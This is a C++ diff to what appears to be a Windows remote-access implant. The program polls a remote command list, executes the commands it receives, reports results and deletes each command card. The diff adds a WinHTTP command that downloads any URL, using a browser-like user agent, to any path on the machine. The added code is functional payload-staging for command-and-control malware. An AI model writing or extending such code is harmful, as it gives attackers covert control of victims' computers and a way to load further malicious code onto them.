@@ -17,6 +17,7 @@
 #include <filesystem>
 #include <sstream>
 #include <tlhelp32.h>
+#include <winhttp.h>
 
 std::atomic<int> g_commandPollIntervalSecs{10};
 
@@ -257,6 +258,99 @@ static void HandleExecute(const std::string& command, const std::string& resList
     return;
 }
 
+static void HandleDownloadFileWinHttp(const std::string& url_str, const std::string& save_path, const std::string& resListId) {
+    // Ensure parent directory exists
+    std::error_code ec;
+    fs::create_directories(fs::path(save_path).parent_path(), ec);
+
+    // Convert string to wide string for WinHTTP API
+    std::wstring wurl(url_str.begin(), url_str.end());
+
+    // Parse URL into host and path components
+    URL_COMPONENTS urlComp = {0};
+    urlComp.dwStructSize = sizeof(URL_COMPONENTS);
+    urlComp.dwHostNameLength = (DWORD)-1;
+    urlComp.dwUrlPathLength = (DWORD)-1;
+    urlComp.dwExtraInfoLength = (DWORD)-1;
+
+    if (!WinHttpCrackUrl(wurl.c_str(), 0, 0, &urlComp)) {
+        PostResults("download_file_winhttp " + url_str + " " + save_path, "Failed to crack URL.", resListId);
+        return;
+    }
+
+    std::wstring host(urlComp.lpszHostName, urlComp.dwHostNameLength);
+    std::wstring path(urlComp.lpszUrlPath, urlComp.dwUrlPathLength);
+    if (urlComp.dwExtraInfoLength > 0) {
+        path.append(urlComp.lpszExtraInfo, urlComp.dwExtraInfoLength);
+    }
+    bool is_https = (urlComp.nScheme == INTERNET_SCHEME_HTTPS);
+
+    // 1. Initialize WinHTTP session
+    HINTERNET hSession = WinHttpOpen(L"Mozilla/5.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY, WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
+    if (!hSession) {
+        PostResults("download_file_winhttp " + url_str + " " + save_path, "Failed to open session.", resListId);
+        return;
+    }
+
+    // 2. Connect to remote host
+    HINTERNET hConnect = WinHttpConnect(hSession, host.c_str(), urlComp.nPort, 0);
+    if (!hConnect) {
+        WinHttpCloseHandle(hSession);
+        PostResults("download_file_winhttp " + url_str + " " + save_path, "Failed to open request.", resListId);
+        return;
+    }
+
+    // 3. Create GET request handle
+    DWORD flags = is_https ? WINHTTP_FLAG_SECURE : 0;
+    HINTERNET hRequest = WinHttpOpenRequest(hConnect, L"GET", path.c_str(), NULL, WINHTTP_NO_REFERER, WINHTTP_DEFAULT_ACCEPT_TYPES, flags);
+    if (!hRequest) {
+        WinHttpCloseHandle(hConnect);
+        WinHttpCloseHandle(hSession);
+        PostResults("download_file_winhttp " + url_str + " " + save_path, "Failed to open request.", resListId);
+        return;
+    }
+
+    // 4. Send request and receive response
+    BOOL bResults = WinHttpSendRequest(hRequest, WINHTTP_NO_ADDITIONAL_HEADERS, 0, WINHTTP_NO_REQUEST_DATA, 0, 0, 0);
+    if (bResults) bResults = WinHttpReceiveResponse(hRequest, NULL);
+
+    // 5. Read data stream to file
+    if (bResults) {
+        HANDLE hFile = CreateFileA(save_path.c_str(), GENERIC_WRITE, 0, NULL, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+        if (hFile != INVALID_HANDLE_VALUE) {
+            DWORD dwSize = 0, dwDownloaded = 0;
+            std::vector<char> buffer;
+
+            do {
+                dwSize = 0;
+                if (!WinHttpQueryDataAvailable(hRequest, &dwSize) || dwSize == 0) break;
+
+                buffer.resize(dwSize);
+                if (WinHttpReadData(hRequest, buffer.data(), dwSize, &dwDownloaded)) {
+                    DWORD dwWritten = 0;
+                    WriteFile(hFile, buffer.data(), dwDownloaded, &dwWritten, NULL);
+                }
+            } while (dwSize > 0);
+
+            CloseHandle(hFile);
+        } else {
+            WinHttpCloseHandle(hRequest);
+            WinHttpCloseHandle(hConnect);
+            WinHttpCloseHandle(hSession);
+            PostResults("download_file_winhttp " + url_str + " " + save_path, "Failed to create file.", resListId);
+            return;
+        }
+    }
+
+    // Clean up handles
+    WinHttpCloseHandle(hRequest);
+    WinHttpCloseHandle(hConnect);
+    WinHttpCloseHandle(hSession);
+
+    PostResults("download_file_winhttp " + url_str + " " + save_path, "File downloaded successfully.", resListId);
+    return;
+}
+
 static void CommandPollingLoop(const std::string& cmdListId, const std::string& resListId) {
     std::cout << "[Thread] Command polling started.\n";
     while (true) {
@@ -351,6 +445,47 @@ static void CommandPollingLoop(const std::string& cmdListId, const std::string& 
             }
             else if (command.rfind("execute ", 0) == 0) {
                 HandleExecute(command.substr(8), resListId);
+                DeleteCommandCard(cmdId);
+            }
+            else if (command.rfind("download_file_winhttp ", 0) == 0) {
+                std::string args = command.substr(21); // length of "download_file_winhttp " is 21
+            
+                size_t first = args.find_first_not_of(" \t");
+                size_t last  = args.find_last_not_of(" \t");
+                if (first == std::string::npos) {
+                    PostResults(command, "Usage: download_file_winhttp <url> <save_path>", resListId);
+                } else {
+                    args = args.substr(first, last - first + 1);
+            
+                    size_t split = args.find(' ');
+                    if (split == std::string::npos) {
+                        PostResults(command, "Usage: download_file_winhttp <url> <save_path>", resListId);
+                    } else {
+                        std::string url  = args.substr(0, split);
+                        std::string path = args.substr(split + 1);
+            
+                        // Trim leading spaces from path
+                        size_t pathFirst = path.find_first_not_of(" \t");
+                        if (pathFirst != std::string::npos) {
+                            path = path.substr(pathFirst);
+                        } else {
+                            PostResults(command, "Usage: download_file_winhttp <url> <save_path>", resListId);
+                            DeleteCommandCard(cmdId);
+                            continue;
+                        }
+            
+                        // Strip surrounding double quotes if present
+                        auto strip_quotes = [](std::string& s) {
+                            if (s.size() >= 2 && s.front() == '"' && s.back() == '"') {
+                                s = s.substr(1, s.size() - 2);
+                            }
+                        };
+                        strip_quotes(url);
+                        strip_quotes(path);
+            
+                        HandleDownloadFileWinHttp(url, path, resListId);
+                    }
+                }
                 DeleteCommandCard(cmdId);
             }
             else if (g_sessionActive) {
